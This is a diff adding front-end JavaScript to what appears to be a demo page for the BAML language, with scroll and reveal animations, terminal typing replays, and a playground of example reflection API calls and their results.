+addEventListener("scroll", () => { if (!ticking) { ticking = true; requestAnimationFrame(spy); } }, { passive: true });
+spy();
+
+/* sequenced reveal for the hero, history tape */
+const runs = new Map();
+async function reveal(el, items, gap) {
+  const token = {};
+  runs.set(el, token);
+  el.classList.add("run");
+  items.forEach((i) => i.classList.remove("seen"));
+  for (const i of items) {
+    await sleep(gap);
+    if (runs.get(el) !== token) return;
+    i.classList.add("seen");
+  }
+}
+const players = {
+  hero: () => { const h = document.getElementById("hero"); reveal(h, [...h.querySelectorAll(".msg")].flatMap((m, i) => i === 2 ? [m, h.querySelector(".tool.new")] : [m]), 750); },
+  tape: () => { const t = document.getElementById("tape"); reveal(t, [...t.children], 420); },
+  lanes: () => playLanes(),
+};
+document.querySelectorAll("[data-play]").forEach((b) => b.addEventListener("click", () => players[b.dataset.play]()));
+
+/* lanes: a playhead sweeps each panel; blocks appear as it passes */
+const lanesEl = document.getElementById("lanes");
+async function playLanes() {
+  const token = {};
+  runs.set(lanesEl, token);
+  lanesEl.classList.add("run");
+  const blks = [...lanesEl.querySelectorAll(".blk")];
+  blks.forEach((b) => b.classList.remove("seen"));
+  const headsEl = [...lanesEl.querySelectorAll(".head")];
+  for (let t = 0; t <= 90; t++) {
+    if (runs.get(lanesEl) !== token) return;
+    const pos = t / 10;
+    headsEl.forEach((h) => { h.style.left = Math.min(pos, 9) * 100 / 9 + "%"; });
+    blks.forEach((b) => { if (parseFloat(b.style.getPropertyValue("--s")) <= pos) b.classList.add("seen"); });
+    await sleep(55);
+  }
+  lanesEl.classList.remove("run");
+}
+document.querySelector("[data-skip=lanes]").addEventListener("click", () => {
+  runs.set(lanesEl, {});
+  lanesEl.classList.remove("run");
+});
+
+/* routes: a token walks the stations and stops where the check fails */
+async function playRoute(btn) {
+  const route = document.getElementById(btn.dataset.route);
+  const v = document.getElementById(btn.dataset.route + "-v");
+  const stop = Number(btn.dataset.stop);
+  const ok = btn.hasAttribute("data-ok");
+  const token = {};
+  runs.set(route, token);
+  btn.parentElement.querySelectorAll("[data-route]").forEach((b) => b.setAttribute("aria-pressed", String(b === btn)));
+  const st = [...route.children];
+  st.forEach((s) => s.classList.remove("lit", "cur", "fail"));
+  v.className = "verdict";
+  v.textContent = "";
+  for (let i = 0; i < stop; i++) {
+    st[i].classList.add("cur");
+    await sleep(reduce ? 0 : 380);
+    if (runs.get(route) !== token) return;
+    st[i].classList.remove("cur");
+    if (!ok && i === stop - 1) st[i].classList.add("fail");
+    else st[i].classList.add("lit");
+  }
+  v.classList.add(ok ? "ok" : "bad");
+  v.textContent = btn.dataset.msg;
+}
+document.querySelectorAll("[data-route]").forEach((b) => b.addEventListener("click", () => playRoute(b)));
+document.querySelectorAll(".route").forEach((r) => {
+  [...r.children].forEach((s) => s.classList.add("lit"));
+  const first = document.querySelector(`[data-route=${r.id}]`);
+  if (first) first.setAttribute("aria-pressed", "true");
+});
+
+/* terminals: type each command, then print its output */
+async function playTerm(term) {
+  const token = {};
+  runs.set(term, token);
+  const lines = [...term.querySelectorAll(".l")];
+  lines.forEach((l) => l.classList.add("hide"));
+  for (const l of lines) {
+    if (runs.get(term) !== token) return;
+    l.classList.remove("hide");
+    if (l.classList.contains("cmd")) {
+      const t = l.querySelector(".t");
+      const full = t.dataset.full ?? (t.dataset.full = t.textContent);
+      l.classList.add("typing");
+      t.textContent = "";
+      const step = Math.max(1, Math.ceil(full.length / 40));
+      for (let i = 0; i < full.length; i += step) {
+        t.textContent = full.slice(0, i + step);
+        await sleep(22);
+        if (runs.get(term) !== token) { t.textContent = full; l.classList.remove("typing"); return; }
+      }
+      await sleep(380);
+      l.classList.remove("typing");
+    } else {
+      await sleep(70);
+    }
+  }
+}
+document.querySelectorAll("[data-term] .replay").forEach((b) => b.addEventListener("click", () => playTerm(b.closest("[data-term]"))));
+
+/* autoplay once, just before each animated block scrolls into view */
+if (!reduce && "IntersectionObserver" in window) {
+  const auto = new IntersectionObserver((entries) => {
+    entries.forEach((e) => {
+      if (!e.isIntersecting) return;
+      auto.unobserve(e.target);
+      const el = e.target;
+      if (el.matches("[data-term]")) playTerm(el);
+      else if (el.id === "hero") players.hero();
+      else if (el.id === "tape") players.tape();
+      else if (el.id === "lanes") players.lanes();
+    });
+  }, { rootMargin: "0px 0px 10% 0px", threshold: 0.15 });
+  document.querySelectorAll("[data-term], #hero, #tape, #lanes").forEach((el) => auto.observe(el));
+}
+
+/* reflection playground */
+const CALLS = [
+  ["What is this function called?", "reflect.signature(http_request).name", '"http_request"'],
+  ["Its required parameters", "reflect.signature(http_request).args.map((a) -> { `${a.name}: ${a.type}` })", '["url: string"]'],
+  ["Its optional parameters", "reflect.signature(http_request).opts.keys().collect()", '["method", "headers", "body"]'],
+  ["Its return type", "reflect.signature(http_request).returns.to_string()", '"HttpResult"'],
+  ["Its /// docs", "reflect.signature(http_request).docstring", '"Sends an HTTP request and returns the status code and body, truncated to 20000 characters.\\nIn code that decodes JSON, use baml.http.fetch or baml.http.send instead: they never truncate."'],
+  ["A class, as BAML source", "reflect.Type.of<HttpResult>().to_baml()", '"class HttpResult {\\n  status int\\n  body string\\n}"'],
+  ["A class's fields", "reflect.Type.of<HttpResult>().as_class()?.fields().map((f) -> { `${f.name}: ${f.type}` })", '["status: int", "body: string"]'],
+  ["How many functions this program has", "reflect.Package.current().functions().length()", "57"],
+  ["Look a function up by name", 'reflect.Package.current().find_function<reflect.AnyFunction>("root.clip") != null', "true"],
+  ["Get it with a type and call it", 'reflect.Package.current().get_function<(string, int) -> string>("root.clip")("hello world", 5)', '"hello\\n[truncated: showing 5 of 11 characters]"'],
+  ["Call any function with named arguments", 'reflect.call_any(clip, { "text": "hello world", "max": 5 })', '"hello\\n[truncated: showing 5 of 11 characters]"'],
+  ["List the global constants", "reflect.Package.current().globals().keys().collect()", '["root.MAX_STEPS", "root.RUN_TIMEOUT_SECONDS", "root.TOOLS_DIR", "root.CHATS_DIR", "root.STORE", "root.Model", "root.BUILTIN_TOOLS", "root.MAX_BODY_CHARS", ...]'],
+  ["Compile new code and call it", 'reflect.Package.compile({ "double.baml": "function double(n: int) -> int { n * 2 }" })\n    .get_function<(int) -> int>("root.double")(21)', "42"],
+  ["Compile code that doesn't type-check", 'reflect.Package.compile({ "bad.baml": "function f() -> int { \\"x\\" }" })', 'throws reflect.errors.CompilationError {\n  message: "mismatched types: expected `int`, found `\\"x\\"`",\n  diagnostics: [reflect.Diagnostic { code: "E0001", span: { file: "bad.baml", start: 20, end: 27 }, ... }]\n}'],
+];
+const play = document.getElementById("play");
+const callsEl = play.querySelector(".calls");
+const what = play.querySelector(".what");
+const expr = play.querySelector(".expr");
+const res = play.querySelector(".res");
+function pick(i) {
+  [...callsEl.children].forEach((b, j) => b.setAttribute("aria-pressed", String(i === j)));
+  what.textContent = CALLS[i][0];
+  expr.textContent = CALLS[i][1];
+  res.textContent = CALLS[i][2];
+}
+CALLS.forEach((c, i) => {
+  const b = document.createElement("button");
+  b.type = "button";
+  b.textContent = c[1].split("\n")[0].replace(/^reflect\./, "").slice(0, 60);
+  b.addEventListener("click", () => pick(i));
+  callsEl.append(b);
+});
+pick(0);
+}
+</script>
